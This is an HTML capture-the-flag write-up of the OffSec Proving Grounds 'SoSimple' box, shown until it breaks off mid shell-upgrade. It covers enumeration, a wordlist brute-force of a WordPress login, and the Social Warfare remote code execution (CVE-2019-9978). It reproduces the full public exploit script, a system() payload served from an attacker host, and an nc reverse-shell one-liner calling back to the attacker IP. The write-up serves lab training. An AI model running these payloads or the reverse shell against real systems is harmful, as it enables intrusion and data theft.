@@ -1,0 +1,974 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>OffSec SoSimple - OffSec PG Writeup · Akshit</title>
+<meta name="description" content="OffSec SoSimple (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="theme-color" content="#030508">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://akshitsec.com/writeups/pg-sosimple.html">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://akshitsec.com/writeups/pg-sosimple.html">
+<meta property="og:title" content="OffSec SoSimple - OffSec PG Writeup · Akshit">
+<meta property="og:description" content="OffSec SoSimple (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta property="og:image" content="https://akshitsec.com/assets/img/link-preview.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="OffSec SoSimple - OffSec PG Writeup · Akshit">
+<meta name="twitter:description" content="OffSec SoSimple (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="twitter:image" content="https://akshitsec.com/assets/img/link-preview.jpg">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="/assets/img/apple-touch-icon.png">
+<link rel="manifest" href="/site.webmanifest">
+<link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../assets/css/style.css">
+<link rel="stylesheet" href="../assets/css/writeup.css">
+</head>
+<body class="wu-page">
+<a class="skip-link" href="#main-content">Skip to content</a>
+<div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
+<div class="bg-glow" aria-hidden="true"></div>
+<div class="noise" aria-hidden="true"></div>
+
+<header class="topbar scrolled">
+  <div class="wrap">
+    <a class="brand" href="../" aria-label="Akshit - home"><span class="logo">A</span>Akshit</a>
+    <a class="btn-sm wu-back" href="./">← all writeups</a>
+  </div>
+</header>
+
+<main class="wu-wrap" id="main-content">
+  <header class="wu-head">
+    <p class="eyebrow">OffSec PG · Linux · ~16 min read</p>
+    <h1>OffSec SoSimple</h1>
+    <div class="wu-meta"><span class="wu-pill">Linux</span></div>
+    <p class="wu-path">WPScan <span class="arr">→</span> Social Warfare RCE (CVE-2019-9978) <span class="arr">→</span> leaked SSH key <span class="arr">→</span> sudo service <span class="arr">→</span> sudo script <span class="arr">→</span> root</p>
+    <div class="tags"><span class="tag">Linux</span><span class="tag">WordPress</span><span class="tag">CVE-2019-9978</span><span class="tag">SSH Key Reuse</span><span class="tag">Sudo Abuse</span></div>
+    <p class="wu-note">Capture flags are redacted. Lab IPs are on private training VPN ranges.</p>
+  </header>
+
+  <div class="wu-grid">
+    <aside class="wu-toc" aria-label="Contents"><p>contents</p><div class="toc">
+<ul>
+<li><a href="#overview">Overview</a></li>
+<li><a href="#about-this-lab">About This Lab</a></li>
+<li><a href="#learning-objectives">Learning Objectives</a></li>
+<li><a href="#lab-description">Lab Description</a></li>
+<li><a href="#attack-path">Attack Path</a></li>
+<li><a href="#walkthrough">Walkthrough</a><ul>
+<li><a href="#1-reconnaissance-nmap">1. Reconnaissance – Nmap</a></li>
+<li><a href="#2-directory-enumeration-gobuster">2. Directory Enumeration – Gobuster</a></li>
+<li><a href="#3-wordpress-enumeration-wpscan">3. WordPress Enumeration – WPScan</a></li>
+<li><a href="#4-credential-brute-force">4. Credential Brute-Force</a></li>
+<li><a href="#5-exploitation-social-warfare-rce-cve-2019-9978">5. Exploitation – Social Warfare RCE (CVE-2019-9978)</a></li>
+<li><a href="#6-reverse-shell">6. Reverse Shell</a></li>
+<li><a href="#7-post-exploitation-enumeration-as-www-data">7. Post-Exploitation – Enumeration as www-data</a></li>
+<li><a href="#8-lateral-movement-ssh-as-max">8. Lateral Movement – SSH as max</a></li>
+<li><a href="#9-privilege-escalation-max-steven-sudo-service">9. Privilege Escalation – max → steven (sudo service)</a></li>
+<li><a href="#10-privilege-escalation-steven-root-sudo-script">10. Privilege Escalation – steven → root (sudo script)</a></li>
+<li><a href="#11-flags">11. Flags</a></li>
+<li><a href="#lessons-learned">Lessons Learned</a></li>
+</ul>
+</li>
+</ul>
+</div>
+</aside>
+    <article class="wu-body">
+<h2 id="overview">Overview</h2>
+<table>
+<thead>
+<tr>
+<th>Detail</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Box</strong></td>
+<td>SoSimple (OffSec Proving Grounds)</td>
+</tr>
+<tr>
+<td><strong>OS</strong></td>
+<td>Ubuntu Linux</td>
+</tr>
+<tr>
+<td><strong>IP</strong></td>
+<td><code>192.168.164.78</code> / <code>192.168.246.78</code></td>
+</tr>
+<tr>
+<td><strong>Skills</strong></td>
+<td>Nmap, Gobuster, WPScan, WordPress plugin RCE, SSH key reuse, sudo abuse</td>
+</tr>
+</tbody>
+</table>
+<h2 id="about-this-lab">About This Lab</h2>
+<p>Engage in enumeration, web enumeration, and WordPress enumeration techniques to identify vulnerabilities. Utilize privilege escalation strategies and harness the abuse of sudo permissions to enhance your access. This lab is designed to capitalize on your skills in vulnerability exploitation.</p>
+<h2 id="learning-objectives">Learning Objectives</h2>
+<p><strong>After completion of this lab, learners will be able to:</strong></p>
+<ul>
+<li>Enumerate the target with Nmap and identify the WordPress site and plugins using wpscan.</li>
+<li>Exploit the Social Warfare plugin to gain remote code execution.</li>
+<li>Pivot to a full reverse shell and enumerate user home directories.</li>
+<li>Locate and use a leaked private SSH key to gain access as user max.</li>
+<li>Exploit misconfigured sudo permissions to escalate to root by creating and executing a privileged script.</li>
+</ul>
+<h2 id="lab-description">Lab Description</h2>
+<p>In this lab, an outdated WordPress plugin (Social Warfare) is exploited to gain remote code execution. From there, a private SSH key is leaked, granting access to a user account. Misconfigured sudo permissions are then abused to escalate privileges by creating and running a script as root.</p>
+<hr />
+<h2 id="attack-path">Attack Path</h2>
+<pre><code>Nmap → Gobuster → WPScan → Social Warfare RCE → Reverse Shell (www-data)
+    → SSH key leak → max → sudo service → steven → sudo script → root
+
+</code></pre>
+<hr />
+<h1 id="walkthrough">Walkthrough</h1>
+<h2 id="1-reconnaissance-nmap">1. Reconnaissance – Nmap</h2>
+<p>Scanned the target to identify open ports and services:</p>
+<pre><code>nmap -p- 192.168.164.78 --min-rate 10000 -sCV
+
+</code></pre>
+<pre><code class="language-shell">└─$ nmap -p- 192.168.164.78 --min-rate 10000 -sCV
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-07-18 05:53 -0400
+Nmap scan report for 192.168.164.78
+Host is up (0.091s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.1 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   3072 5b:55:43:ef:af:d0:3d:0e:63:20:7a:f4:ac:41:6a:45 (RSA)
+|   256 53:f5:23:1b:e9:aa:8f:41:e2:18:c6:05:50:07:d8:d4 (ECDSA)
+|_  256 55:b7:7b:7e:0b:f5:4d:1b:df:c3:5d:a1:d7:68:a9:6b (ED25519)
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+|_http-title: So Simple
+|_http-server-header: Apache/2.4.41 (Ubuntu)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 19.25 seconds
+
+</code></pre>
+<h3 id="findings">Findings</h3>
+<blockquote>
+<ul>
+<li>Port 22: OpenSSH 8.2p1 on Ubuntu</li>
+<li>Port 80: Apache HTTPD 2.4.41 on Ubuntu (serving a simple webpage)</li>
+</ul>
+</blockquote>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 1" src="img/pg-sosimple/01.webp" /></p>
+<hr />
+<h2 id="2-directory-enumeration-gobuster">2. Directory Enumeration – Gobuster</h2>
+<h3 id="root-directory">Root Directory</h3>
+<pre><code class="language-shell">gobuster dir -u http://192.168.164.78/ -w /usr/share/wordlists/dirb/common.txt
+
+</code></pre>
+<pre><code class="language-shell">└─$ gobuster dir -u http://192.168.164.78/ -w /usr/share/wordlists/dirb/common.txt
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) &amp; Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://192.168.164.78/
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+.hta                 (Status: 403) [Size: 279]
+.htaccess            (Status: 403) [Size: 279]
+.htpasswd            (Status: 403) [Size: 279]
+index.html           (Status: 200) [Size: 495]
+server-status        (Status: 403) [Size: 279]
+wordpress            (Status: 301) [Size: 320] [--&gt; http://192.168.164.78/wordpress/]                                                                                 
+Progress: 4613 / 4613 (100.00%)
+===============================================================
+Finished
+===============================================================
+
+</code></pre>
+<p><strong>Discovered Paths:</strong></p>
+<blockquote>
+<ul>
+<li><code>/index.html</code> (Status: 200)</li>
+<li><code>/wordpress</code> (Status: 301)</li>
+</ul>
+</blockquote>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 2" src="img/pg-sosimple/02.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 3" src="img/pg-sosimple/03.webp" /></p>
+<h3 id="wordpress-directory">WordPress Directory</h3>
+<pre><code class="language-shell">gobuster dir -u http://192.168.164.78/wordpress -w /usr/share/wordlists/dirb/common.txt
+
+</code></pre>
+<pre><code class="language-shell">└─$ gobuster dir -u http://192.168.164.78/wordpress -w /usr/share/wordlists/dirb/common.txt
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) &amp; Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://192.168.164.78/wordpress
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+.htaccess            (Status: 403) [Size: 279]
+.htpasswd            (Status: 403) [Size: 279]
+.hta                 (Status: 403) [Size: 279]
+index.php            (Status: 301) [Size: 0] [--&gt; http://192.168.164.78/wordpress/]
+wp-admin             (Status: 301) [Size: 329] [--&gt; http://192.168.164.78/wordpress/wp-admin/]                                                                        
+wp-content           (Status: 301) [Size: 331] [--&gt; http://192.168.164.78/wordpress/wp-content/]                                                                      
+wp-includes          (Status: 301) [Size: 332] [--&gt; http://192.168.164.78/wordpress/wp-includes/]                                                                     
+xmlrpc.php           (Status: 405) [Size: 42]
+Progress: 4613 / 4613 (100.00%)
+===============================================================
+Finished
+===============================================================
+
+</code></pre>
+<p><strong>Important Directories Found:</strong></p>
+<ul>
+<li><code>/wp-admin</code></li>
+<li><code>/wp-content</code></li>
+</ul>
+<hr />
+<h2 id="3-wordpress-enumeration-wpscan">3. WordPress Enumeration – WPScan</h2>
+<p>Enumerated users and all plugins:</p>
+<pre><code class="language-shell">wpscan --url http://192.168.246.78/wordpress -e ap,u
+
+</code></pre>
+<pre><code class="language-shell">└─$ wpscan --url http://192.168.246.78/wordpress -e ap,u
+
+[i] Plugin(s) Identified:
+
+[+] simple-cart-solution
+ | Location: http://192.168.246.78/wordpress/wp-content/plugins/simple-cart-solution/
+ | Last Updated: 2022-04-17T20:50:00.000Z
+ | [!] The version is out of date, the latest version is 1.0.2
+ |
+ | Found By: Urls In Homepage (Passive Detection)
+ |
+ | Version: 0.2.0 (100% confidence)
+ | Found By: Query Parameter (Passive Detection)
+ |  - http://192.168.246.78/wordpress/wp-content/plugins/simple-cart-solution/assets/dist/js/public.js?ver=0.2.0
+ | Confirmed By:
+ |  Readme - Stable Tag (Aggressive Detection)
+ |   - http://192.168.246.78/wordpress/wp-content/plugins/simple-cart-solution/readme.txt
+ |  Readme - ChangeLog Section (Aggressive Detection)
+ |   - http://192.168.246.78/wordpress/wp-content/plugins/simple-cart-solution/readme.txt
+
+[+] social-warfare
+ | Location: http://192.168.246.78/wordpress/wp-content/plugins/social-warfare/
+ | Last Updated: 2025-03-18T09:37:00.000Z
+ | [!] The version is out of date, the latest version is 4.5.6
+ |
+ | Found By: Urls In Homepage (Passive Detection)
+ | Confirmed By: Comment (Passive Detection)
+ |
+ | Version: 3.5.0 (100% confidence)
+ | Found By: Comment (Passive Detection)
+ |  - http://192.168.246.78/wordpress/, Match: 'Social Warfare v3.5.0'
+ | Confirmed By:
+ |  Query Parameter (Passive Detection)
+ |   - http://192.168.246.78/wordpress/wp-content/plugins/social-warfare/assets/css/style.min.css?ver=3.5.0
+ |   - http://192.168.246.78/wordpress/wp-content/plugins/social-warfare/assets/js/script.min.js?ver=3.5.0
+ |  Readme - Stable Tag (Aggressive Detection)
+ |   - http://192.168.246.78/wordpress/wp-content/plugins/social-warfare/readme.txt
+ |  Readme - ChangeLog Section (Aggressive Detection)
+ |   - http://192.168.246.78/wordpress/wp-content/plugins/social-warfare/readme.txt
+
+
+[i] User(s) Identified:
+
+[+] admin
+ | Found By: Author Posts - Author Pattern (Passive Detection)
+ | Confirmed By:
+ |  Rss Generator (Passive Detection)
+ |  Wp Json Api (Aggressive Detection)
+ |   - http://192.168.246.78/wordpress/index.php/wp-json/wp/v2/users/?per_page=100&amp;page=1
+ |  Author Id Brute Forcing - Author Pattern (Aggressive Detection)
+ |  Login Error Messages (Aggressive Detection)
+
+[+] max
+ | Found By: Author Id Brute Forcing - Author Pattern (Aggressive Detection)
+ | Confirmed By: Login Error Messages (Aggressive Detection)
+
+</code></pre>
+<h3 id="key-findings">Key Findings</h3>
+<ul>
+<li><strong>Users:</strong> <code>admin</code>, <code>max</code></li>
+<li><strong>Vulnerable plugin:</strong> <code>social-warfare</code> v3.5.0 (out of date, latest is 4.5.6)</li>
+</ul>
+<hr />
+<h2 id="4-credential-brute-force">4. Credential Brute-Force</h2>
+<p>Attempted to brute-force the password for user <code>max</code>:</p>
+<pre><code>wpscan --url &quot;http://192.168.246.78/wordpress&quot; -U max -P /usr/share/wordlists/rockyou.txt
+
+</code></pre>
+<pre><code>└─$ wpscan --url &quot;http://192.168.246.78/wordpress&quot; -U max -P /usr/share/wordlists/rockyou.txt
+
+Trying max / mystic Time: 00:03:35 &lt;      &gt; (5960 / 14350352)  0.04%  ETA: ??:??:??
+
+[!] Valid Combinations Found:
+ | Username: max, Password: opensesame
+
+</code></pre>
+<h3 id="credentials-found">Credentials Found</h3>
+<blockquote>
+<ul>
+<li>Username: <code>max</code></li>
+<li>Password: <code>opensesame</code></li>
+</ul>
+</blockquote>
+<p>Logged in to WordPress admin at <code>http://192.168.246.78/wordpress/wp-admin</code>:</p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 4" src="img/pg-sosimple/04.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 5" src="img/pg-sosimple/05.webp" /></p>
+<p>Nothing useful was found in the WordPress dashboard, so I moved to the plugin exploit vector.</p>
+<hr />
+<h2 id="5-exploitation-social-warfare-rce-cve-2019-9978">5. Exploitation – Social Warfare RCE (CVE-2019-9978)</h2>
+<p>The WPScan results showed <code>social-warfare</code> v3.5.0 is vulnerable. Searched for the exploit and found it on the WPScan vulnerability database:</p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 6" src="img/pg-sosimple/06.webp" /></p>
+<p>https://wpscan.com/vulnerability/7b412469-cc03-4899-b397-38580ced5618/</p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 7" src="img/pg-sosimple/07.webp" /></p>
+<h3 id="exploit-instructions">Exploit Instructions</h3>
+<pre><code>1. Create payload file and host it on a location accessible by a targeted website. Payload content : &quot;&lt;pre&gt;system('cat /etc/passwd')&lt;/pre&gt;&quot;
+
+2. Visit http://WEBSITE/wp-admin/admin-post.php?swp_debug=load_options&amp;swp_url=http://ATTACKER_HOST/payload.txt
+
+3. Content of /etc/passwd will be returned
+
+</code></pre>
+<h3 id="step-1-create-the-payload">Step 1 – Create the Payload</h3>
+<pre><code>nano payload.txt
+
+</code></pre>
+<p>Payload content:</p>
+<pre><code>&lt;pre&gt;system('cat /etc/passwd')&lt;/pre&gt;
+
+</code></pre>
+<h3 id="step-2-host-the-payload">Step 2 – Host the Payload</h3>
+<p>Started a Python HTTP server in the same directory as the payload:</p>
+<pre><code>python3 -m http.server 80
+
+</code></pre>
+<p>This starts a web server on <strong>port 80</strong> serving the <strong>current directory</strong>.</p>
+<p>Verified the server is running by checking <code>ip a</code> for the attacker IP and browsing to it:</p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 8" src="img/pg-sosimple/08.webp" /></p>
+<pre><code>http://192.168.45.246/
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 9" src="img/pg-sosimple/09.webp" /></p>
+<p>Confirmed <code>payload.txt</code> is accessible.</p>
+<h3 id="step-3-trigger-the-exploit">Step 3 – Trigger the Exploit</h3>
+<p>Browsed to the vulnerable endpoint:</p>
+<pre><code>http://192.168.246.78/wordpress/wp-admin/admin-post.php?swp_debug=load_options&amp;swp_url=http://192.168.45.246/payload.txt
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 10" src="img/pg-sosimple/10.webp" /></p>
+<p>The payload executed and returned <code>/etc/passwd</code> - confirmed RCE. Whatever is placed in <code>payload.txt</code> will be executed on the target machine.</p>
+<h3 id="alternative-using-searchsploit">Alternative: Using searchsploit</h3>
+<p>Could have also used <code>searchsploit</code> to find the exploit:</p>
+<pre><code>searchsploit social warfare
+
+</code></pre>
+<pre><code class="language-shell">└─$ searchsploit social warfare
+-------------------------------------------------------------- ---------------------------------
+ Exploit Title                                                |  Path
+-------------------------------------------------------------- ---------------------------------
+Social Warfare WordPress Plugin 3.5.2 - Remote Code Execution | multiple/webapps/52346.py
+WordPress Plugin Social Warfare &lt; 3.5.3 - Remote Code Executi | php/webapps/46794.py
+-------------------------------------------------------------- ---------------------------------
+Shellcodes: No Results
+
+</code></pre>
+<p>Download the relevant exploit:</p>
+<pre><code>searchsploit -m 46794.py
+
+</code></pre>
+<h3 id="exploit-code-analysis-46794py">Exploit Code Analysis (46794.py)</h3>
+<pre><code class="language-python">└─$ cat 46794.py 
+# Title: RCE in Social Warfare Plugin Wordpress ( &lt;=3D3.5.2 )
+# Date: March, 2019
+# Researcher: Luka Sikic
+# Exploit Author: hash3liZer
+# Download Link: https://wordpress.org/plugins/social-warfare/
+# Reference: https://wpvulndb.com/vulnerabilities/9259?fbclid=3DIwAR2xLSnan=ccqwZNqc2c7cIv447Lt80mHivtyNV5ZXGS0ZaScxIYcm1XxWXM
+# Github: https://github.com/hash3liZer/CVE-2019-9978
+# Version: &lt;=3D 3.5.2
+# CVE: CVE-2019-9978
+
+import sys
+import requests
+import re
+import urlparse
+import optparse
+
+class EXPLOIT:
+
+        VULNPATH = &quot;wp-admin/admin-post.php?swp_debug=load_options&amp;swp_url=%s&quot;
+
+        def __init__(self, _t, _p):
+                self.target  = _t
+                self.payload = _p
+
+        def engage(self):
+                uri = urlparse.urljoin( self.target, self.VULNPATH % self.payload )
+                r = requests.get( uri )
+                if r.status_code == 500:
+                        print &quot;[*] Received Response From Server!&quot;
+                        rr  = r.text
+                        obj = re.search(r&quot;^(.*)&lt;\!DOCTYPE&quot;, r.text.replace( &quot;\n&quot;, &quot;lnbreak&quot; ))
+                        if obj:
+                                resp = obj.groups()[0]
+                                if resp:
+                                        print &quot;[&lt;] Received: &quot;
+                                        print resp.replace( &quot;lnbreak&quot;, &quot;\n&quot; )
+                                else:
+                                        sys.exit(&quot;[&lt;] Nothing Received for the given payload. Seems like the server is not vulnerable!&quot;)
+                        else:
+                                sys.exit(&quot;[&lt;] Nothing Received for the given payload. Seems like the server is not vulnerable!&quot;)
+                else:
+                        sys.exit( &quot;[~] Unexpected Status Received!&quot; )
+
+def main():
+        parser = optparse.OptionParser(  )
+
+        parser.add_option( '-t', '--target', dest=&quot;target&quot;, default=&quot;&quot;, type=&quot;string&quot;, help=&quot;Target Link&quot; )
+        parser.add_option( ''  , '--payload-uri', dest=&quot;payload&quot;, default=&quot;&quot;, type=&quot;string&quot;, help=&quot;URI where the file payload.txt is located.&quot; )
+
+        (options, args) = parser.parse_args()
+
+        print &quot;[&gt;] Sending Payload to System!&quot;
+        exploit = EXPLOIT( options.target, options.payload )
+        exploit.engage()
+
+if __name__ == &quot;__main__&quot;:
+        main() 
+
+</code></pre>
+<p>This exploit is small. It <strong>doesn't generate a payload or open a shell</strong> - it simply <strong>tells the vulnerable WordPress plugin to fetch a file from a URL you provide</strong> and prints whatever comes back.</p>
+<h4 id="how-it-works">How It Works</h4>
+<p><strong>Imports:</strong></p>
+<pre><code>import sys
+import requests
+import re
+import urlparse
+import optparse
+
+</code></pre>
+<ul>
+<li><code>requests</code> → send HTTP requests</li>
+<li><code>re</code> → regular expressions</li>
+<li><code>urlparse</code> → build URLs</li>
+<li><code>optparse</code> → read command-line arguments</li>
+<li><code>sys</code> → exit the program</li>
+</ul>
+<p><strong>Vulnerable endpoint:</strong></p>
+<pre><code>VULNPATH = &quot;wp-admin/admin-post.php?swp_debug=load_options&amp;swp_url=%s&quot;
+
+</code></pre>
+<p>Given a target <code>http://10.10.10.5/wordpress/</code> and payload URL <code>http://10.10.14.5/payload.txt</code>, the exploit builds:</p>
+<pre><code>http://10.10.10.5/wordpress/wp-admin/admin-post.php?swp_debug=load_options&amp;swp_url=http://10.10.14.5/payload.txt
+
+</code></pre>
+<p>The vulnerable plugin downloads whatever is at <code>payload.txt</code>.</p>
+<p><strong>Constructor:</strong></p>
+<pre><code>def __init__(self, _t, _p):
+    self.target = _t
+    self.payload = _p
+
+</code></pre>
+<p>Stores the target website and payload URL.</p>
+<p><strong>URL building:</strong></p>
+<pre><code>uri = urlparse.urljoin(
+    self.target,
+    self.VULNPATH % self.payload
+)
+
+</code></pre>
+<p>If <code>target = http://victim/wordpress/</code> and <code>payload = http://attacker/payload.txt</code>:</p>
+<pre><code>http://victim/wordpress/wp-admin/admin-post.php?swp_debug=load_options&amp;swp_url=http://attacker/payload.txt
+
+</code></pre>
+<p><strong>Send the request:</strong></p>
+<pre><code>r = requests.get(uri)
+
+</code></pre>
+<p>Equivalent to:</p>
+<pre><code>GET /wordpress/wp-admin/admin-post.php?... HTTP/1.1
+
+</code></pre>
+<p><strong>Check response:</strong></p>
+<pre><code>if r.status_code == 500:
+
+</code></pre>
+<p>The exploit author observed that a vulnerable server often returns <code>HTTP 500 Internal Server Error</code>. Ironically, <strong>HTTP 500 here is treated as a sign the exploit worked</strong>, because the vulnerable code executes and errors while processing the malicious input.</p>
+<p><strong>Extract output:</strong></p>
+<pre><code>obj = re.search(
+    r&quot;^(.*)&lt;\!DOCTYPE&quot;,
+    r.text.replace(&quot;\n&quot;,&quot;lnbreak&quot;)
+)
+
+</code></pre>
+<p>The plugin may return:</p>
+<pre><code>PHP Warning...
+Result...
+&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+...
+
+</code></pre>
+<p>The regex captures <strong>everything before <code>&lt;!DOCTYPE</code></strong>.</p>
+<p><strong>Print result:</strong></p>
+<pre><code>print resp.replace(&quot;lnbreak&quot;,&quot;\n&quot;)
+
+</code></pre>
+<p>Restores newlines so output displays correctly.</p>
+<p><strong>Command-line arguments:</strong></p>
+<pre><code>parser.add_option('-t','--target')
+parser.add_option('--payload-uri')
+
+</code></pre>
+<p>Usage: <code>-t http://victim/wordpress/</code> and <code>--payload-uri http://10.10.14.5/payload.txt</code></p>
+<p><strong>Overall flow:</strong></p>
+<pre><code>You
+ │
+ │  python exploit.py
+ │
+ ▼
+Exploit Script
+ │
+ │  GET
+ ▼
+Victim WordPress
+ │
+ │ downloads
+ ▼
+http://YOUR_IP/payload.txt
+ │
+ │
+ ▼
+Processes payload
+ │
+ ▼
+Returns output
+ │
+ ▼
+Exploit prints it
+
+</code></pre>
+<h3 id="running-the-exploit">Running the Exploit</h3>
+<p>Check help:</p>
+<pre><code>└─$ python2 46794.py -h
+Usage: 46794.py [options]
+
+Options:
+  -h, --help            show this help message and exit
+  -t TARGET, --target=TARGET
+                        Target Link
+  --payload-uri=PAYLOAD
+                        URI where the file payload.txt is located.
+
+</code></pre>
+<p>Execute:</p>
+<pre><code>└─$ python2 46794.py -t http://192.168.246.78/wordpress/ --payload-uri=http://192.168.45.246/payload.txt
+[&gt;] Sending Payload to System!
+[*] Received Response From Server!
+[&lt;] Received: 
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:100:102:systemd Network Management,,,:/run/systemd:/usr/sbin/nologin
+systemd-resolve:x:101:103:systemd Resolver,,,:/run/systemd:/usr/sbin/nologin
+systemd-timesync:x:102:104:systemd Time Synchronization,,,:/run/systemd:/usr/sbin/nologin
+messagebus:x:103:106::/nonexistent:/usr/sbin/nologin
+syslog:x:104:110::/home/syslog:/usr/sbin/nologin
+_apt:x:105:65534::/nonexistent:/usr/sbin/nologin
+tss:x:106:111:TPM software stack,,,:/var/lib/tpm:/bin/false
+uuidd:x:107:112::/run/uuidd:/usr/sbin/nologin
+tcpdump:x:108:113::/nonexistent:/usr/sbin/nologin
+landscape:x:109:115::/var/lib/landscape:/usr/sbin/nologin
+pollinate:x:110:1::/var/cache/pollinate:/bin/false
+sshd:x:111:65534::/run/sshd:/usr/sbin/nologin
+systemd-coredump:x:999:999:systemd Core Dumper:/:/usr/sbin/nologin
+max:x:1000:1000:roel:/home/max:/bin/bash
+lxd:x:998:100::/var/snap/lxd/common/lxd:/bin/false
+mysql:x:112:118:MySQL Server,,,:/nonexistent:/bin/false
+steven:x:1001:1001:Steven,,,:/home/steven:/bin/bash
+
+</code></pre>
+<p>Confirmed RCE - the <code>/etc/passwd</code> file reveals two real users: <code>max</code> and <code>steven</code>.</p>
+<hr />
+<h2 id="6-reverse-shell">6. Reverse Shell</h2>
+<p>Since the payload file controls what runs on the target, the next step is to replace the <code>cat /etc/passwd</code> payload with a reverse shell.</p>
+<p>Generated a reverse shell using https://www.revshells.com/:</p>
+<p><img loading="lazy" decoding="async" alt="pg-sosimple screenshot 11" src="img/pg-sosimple/11.webp" /></p>
+<p>The payload format expected by the exploit is:</p>
+<pre><code>&lt;pre&gt;system('YOUR EXPLOIT')&lt;/pre&gt;
+
+</code></pre>
+<p>Updated <code>payload.txt</code> with the reverse shell:</p>
+<pre><code>nano payload.txt
+
+</code></pre>
+<pre><code>&lt;pre&gt;system(&quot;rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2&gt;&amp;1|nc 192.168.45.246 4444 &gt;/tmp/f&quot;)&lt;/pre&gt;
+
+</code></pre>
+<p>Started the listener:</p>
+<pre><code>rlwrap -cAr nc -lvnp 4444
+
+</code></pre>
+<p>Triggered the exploit again by browsing to:</p>
+<pre><code>http://192.168.246.78/wordpress/wp-admin/admin-post.php?swp_debug=load_options&amp;swp_url=http://192.168.45.246/payload.txt
+
+</code></pre>
+<p>Got a reverse shell:</p>
+<pre><code>└─$ rlwrap -cAr nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [192.168.45.246] from (UNKNOWN) [192.168.246.78] 39196
+sh: 0: can't access tty; job control turned off
+$ 
+
+</code></pre>
+<h3 id="shell-upgrade">Shell Upgrade</h3>
+<p>Spawned an interactive bash shell:</p>
+<pre><code>bash -i
+
+</code></pre>
+<pre><code>$ bash -i
+bash: cannot set terminal process group (954): Inappropriate ioctl for device
+bash: no job control in this shell
+www-data@so-simple:/var/www/html/wordpress/wp-admin$ 
+
+</code></pre>
+<p>Full PTY upgrade:</p>
+<pre><code>python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+
+</code></pre>
+<p>Then on the attacking machine:</p>
+<pre><code>Ctrl+Z
+
+</code></pre>
+<p>Run:</p>
+<pre><code>stty raw -echo
+fg
+
+</code></pre>
+<p>Press Enter twice, then in the target shell:</p>
